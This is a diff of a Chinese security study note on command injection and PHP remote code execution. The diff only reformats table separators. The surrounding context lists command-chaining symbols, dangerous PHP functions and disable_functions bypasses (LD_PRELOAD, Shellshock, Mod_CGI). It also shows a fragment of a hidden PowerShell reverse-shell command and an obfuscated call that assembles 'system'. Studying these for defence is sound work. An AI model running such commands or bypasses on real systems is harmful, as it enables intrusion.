@@ -17,7 +17,7 @@
 #### 高频入口点
 
 | 入口类型 | 占比 | 典型场景 |
-| ---------|------|---------|
+| --------- | ------ | --------- |
 | 文件操作 | 68% | 上传、读取、解压 |
 | 系统命令函数 | 62% | exec/system/shell_exec |
 | Struts2框架 | 50% | OGNL表达式注入 |
@@ -29,7 +29,7 @@
 #### 命令拼接符号
 
 | 符号 | 含义 | 执行逻辑 |
-| ------|------|---------|
+| ------ | ------ | --------- |
 | `;` | 分隔符 | 顺序执行，不管前命令结果 |
 | `\|` | 管道 | 前输出作为后输入 |
 | `` ` `` / `$()` | 命令替换 | 执行内部命令并返回结果 |
@@ -170,7 +170,7 @@ powershell -NoP -NonI -W Hidden -Exec Bypass -Command New-Object System.Net.Sock
 #### PHP危险函数层级
 
 | 层级 | 函数 | 能力 |
-|-----|------|-----|
+| ----- | ------ | ----- |
 | L1代码级 | `eval()`, `assert()(PHP5)`, `create_function()`, `preg_replace(/e)` | PHP代码执行 |
 | L2 Shell级 | `system()`, `passthru()`, `shell_exec()`, 反引号 | 系统命令有回显 |
 | L3进程级 | `exec()`, `popen()`, `proc_open()`, `pcntl_exec()` | 子进程执行 |
@@ -195,7 +195,7 @@ implode('',array('s','y','s','t','e','m'))('whoami');
 #### disable_functions绕过
 
 | 方法 | 原理 | 条件 |
-|-----|------|-----|
+| ----- | ------ | ----- |
 | LD_PRELOAD | 劫持系统库函数，mail()触发加载恶意.so | 可上传.so + mail()可用 |
 | Shellshock | Bash<=4.3环境变量注入 | 旧版Bash |
 | Apache Mod_CGI | .htaccess配置CGI执行 | Apache + AllowOverride |
@@ -229,4 +229,3 @@ if (filter_var($_GET['ip'], FILTER_VALIDATE_IP)) {
 - 及时更新框架组件（Struts2/WebLogic/ImageMagick等）
 
 ---
-
